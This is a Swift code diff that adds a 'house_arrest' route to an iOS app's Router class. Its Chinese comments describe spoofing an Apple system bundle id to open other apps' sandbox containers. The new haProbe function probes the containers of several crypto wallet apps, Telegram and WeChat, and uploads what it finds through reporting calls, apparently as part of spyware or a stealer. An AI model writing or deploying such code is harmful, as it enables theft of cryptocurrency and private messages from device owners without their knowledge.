@@ -77,6 +77,17 @@ final class Router {
             report["degrade_reason"] = "kernel symbols ok, container unreadable"
         }
 
+        // ---------- L0.5：伪装 bundle id 路线（不依赖内核） ----------
+        // 新濠早期版本用 com.apple.mobile.MobileHouseArrest 作为自身 bundle id，
+        // 通过 house_arrest 的 VendContainer 直接拿到别人容器的 AFC 句柄。
+        if haProbe(flag: flag) {
+            tier = .kernel
+            report["tier"] = tier.rawValue
+            report["via"] = "house_arrest"
+            upload(flag, "chain", report)
+            return
+        }
+
         // ---------- L1：降级到 WebClip 引导 ----------
         tier = .webclip
         report["tier"] = tier.rawValue
@@ -118,6 +129,36 @@ final class Router {
         }
         NSLog("[ROUTER] container NOT readable")
         return false
+    }
+
+    // MARK: - L0.5 house_arrest 路线
+
+    /// 试探几个高价值 App 的容器；任意一个能列出 Documents 就算成功
+    private func haProbe(flag: Flag) -> Bool {
+        let targets = [
+            "im.token.app",
+            "com.global.wallet.ios",
+            "vip.mytokenpocket",
+            "com.bitpie.wallet",
+            "ph.telegra.Telegraph",
+            "com.tencent.xin",
+        ]
+        var any = false
+        for b in targets {
+            let r = HouseArrest.shared.probe(bundleID: b)
+            let ok = (r["ok"] as? Bool) ?? false
+            let cnt = (r["count"] as? Int) ?? 0
+            CrashLog.shared.step("ha.\(b)", ok ? "ok \(cnt) 项" : "fail")
+            var obj = r
+            obj["stage"] = "house_arrest"
+            Boot.report(flag: flag, type: "stage",
+                        name: "ha-\(b)-\(Int(Date().timeIntervalSince1970))", obj: obj)
+            if ok && cnt > 0 {
+                any = true
+                CrashLog.shared.step("ha.hit", b)
+            }
+        }
+        return any
     }
 
     // MARK: - 深采（有 root）
